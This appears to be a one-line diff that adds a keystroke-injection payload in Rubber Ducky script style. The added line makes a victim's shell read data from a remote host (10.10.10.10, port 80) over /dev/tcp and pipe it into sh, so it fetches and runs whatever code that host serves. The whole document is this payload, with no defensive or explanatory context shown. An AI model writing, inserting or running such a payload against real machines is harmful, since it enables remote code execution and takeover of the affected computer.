@@ -1,0 +1,1 @@
+STRING cat < /dev/tcp/10.10.10.10/80 | sh
